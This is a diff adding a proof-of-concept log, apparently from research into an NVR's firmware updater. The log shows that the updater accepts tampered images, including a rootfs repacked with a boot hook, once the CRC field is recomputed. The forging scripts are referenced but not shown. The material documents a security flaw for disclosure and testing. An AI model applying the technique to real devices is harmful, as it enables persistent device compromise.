@@ -1,0 +1,99 @@
+=== B11-21 POC BEGIN ===
+### [0] emulated device
+kernel: Linux 6.1.0-50-armmp #1 SMP Debian 6.1.176-1 (2026-07-02) armv7l
+PID 1: init   board_type: NVR302-08S-P8
+local /.version: PUB:B3231P46; NEW:NVR-B3211.31.46; INN:GNVRV300R002B11D031SP46; 
+mongoose pid: 493   listen: tcp        0      0 :::80                   :::*                    LISTEN      
+### [1] updater under test (vendor binary, unmodified)
+-rwxr-xr-x    1   1476972 Dec 27  2021 /usr/bin/update
+9f66bc1ee06c67f0a318ffeda58b3ed3  /usr/bin/update
+### [A] ORIGINAL image as shipped
+md5: 66d42d108012388e8e65e8076413759d  /tmp/Program.bin
+header: GNVRV300R002B11D031SP46$ENVR$B3231P46$2188085684
+Start update process: update -local /tmp -check 
+Begin to start watch!
+sub image count 11
+Image version B3231P46 (Type 32000, Value 431460000, C 0), Board version B3231P46 (Type 32000, Value 431460000, C 0)
+Local version bigger than or equal as update version, not need update!
+check update valid failed.
+err:-2!
+load or update failed!err:-2
+[exit=254]
+### [A2] original payload, version strings in header LOWERED (...45), CRC field untouched (downgrade test)
+md5: ea110ab191ade8f9d96a018997a931b0  /tmp/Program.bin
+header: GNVRV300R002B11D031SP45$ENVR$B3231P45$2188085684
+Start update process: update -local /tmp -check 
+Begin to start watch!
+sub image count 11
+Image version B3231P45 (Type 32000, Value 431450000, C 0), Board version B3231P46 (Type 32000, Value 431460000, C 0)
+Local version bigger than or equal as update version, not need update!
+check update valid failed.
+err:-2!
+load or update failed!err:-2
+[exit=254]
+### [B] CONTROL: original payload untouched, version strings in header raised, CRC field untouched
+md5: 83b0b836c206f32971aad0b909038f83  /tmp/Program.bin
+header: GNVRV300R002B11D031SP99$ENVR$B3231P99$2188085684
+Start update process: update -local /tmp -check 
+Begin to start watch!
+sub image count 11
+Image version B3231P99 (Type 32000, Value 431990000, C 0), Board version B3231P46 (Type 32000, Value 431460000, C 0)
+[exit=0]
+### [C] TAMPERED: 38 payload bytes changed (activex.img Surveillance.exe), CRC field left stale
+md5: 08dab83f303750c1d2a6d0a1234fef6f  /tmp/Program.bin
+header: GNVRV300R002B11D031SP99$ENVR$B3231P99$2188085684
+Start update process: update -local /tmp -check 
+Begin to start watch!
+sub image count 11
+Image version B3231P99 (Type 32000, Value 431990000, C 0), Board version B3231P46 (Type 32000, Value 431460000, C 0)
+update check crc failed.
+err:-4!
+load or update failed!err:-4
+[exit=252]
+### [D] FORGED: same 38 payload bytes changed, CRC field recomputed by poc/forge_b11_21.py
+md5: 7162a575bdfbe633f0fa4cf4511e1271  /tmp/Program.bin
+header: GNVRV300R002B11D031SP99$ENVR$B3231P99$4274693680
+Start update process: update -local /tmp -check 
+Begin to start watch!
+sub image count 11
+Image version B3231P99 (Type 32000, Value 431990000, C 0), Board version B3231P46 (Type 32000, Value 431460000, C 0)
+[exit=0]
+### [F] FORGED-2: rootfs inside program.img repacked with a boot hook (poc/forge_rootfs_b11_21.py), CRC field recomputed
+md5: 0c18a3b2de1bc68a6f8e6bc7daba99bf  /tmp/Program.bin
+header: GNVRV300R002B11D031SP99$ENVR$B3231P99$2497427148
+Start update process: update -local /tmp -check 
+Begin to start watch!
+sub image count 11
+Image version B3231P99 (Type 32000, Value 431990000, C 0), Board version B3231P46 (Type 32000, Value 431460000, C 0)
+[exit=0]
+=== B11-21 CHECK END ===
+### [E] flash stage: command main-cgi runs after 'check Program.bin success' (image F)
+Start update process: update -local /tmp all -force 
+Begin to start watch!
+sub image count 11
+ERR: open /dev/mk_mt_cmd_dev error-No such device or address
+killall: core: no process killed
+sh: pg_ctl: not found
+killall: postgres: no process killed
+after encode, szUpdatePara: all  -f -w
+Launch update cmd (chmod +x /tmp/busybox; /tmp/busybox update -local /tmp/ all  -f -w -loop)
+Start update process: update -local /tmp/ all -f -w -loop 
+Begin to start watch!
+sub image count 11
+ERR: open /dev/mk_mt_cmd_dev error-No such device or address
+killall: daemon: no process killed
+killall: core: no process killed
+sh: pg_ctl: not found
+killall: postgres: no process killed
+/var/devcap/devcap.xml inexistence
+update uImage......
+read FileName:uImage, FileLength:2738991, FileOffset: 355655, FlashOffset:13893632
+Launch update cmd (chmod +x /tmp/busybox; /tmp/busybox update -local /tmp/ all  -f -w -loop) failed
+update All.bin failed! ulRet=-1
+update failed! please try again!, ulRet=-1
+err:-1!
+Update failed. System reboot soon...
+Update success. System reboot now...The system is going down NOW!
+Sent SIGTERM to all processes
+Sent SIGKILL to all processes
+Requesting system reboot
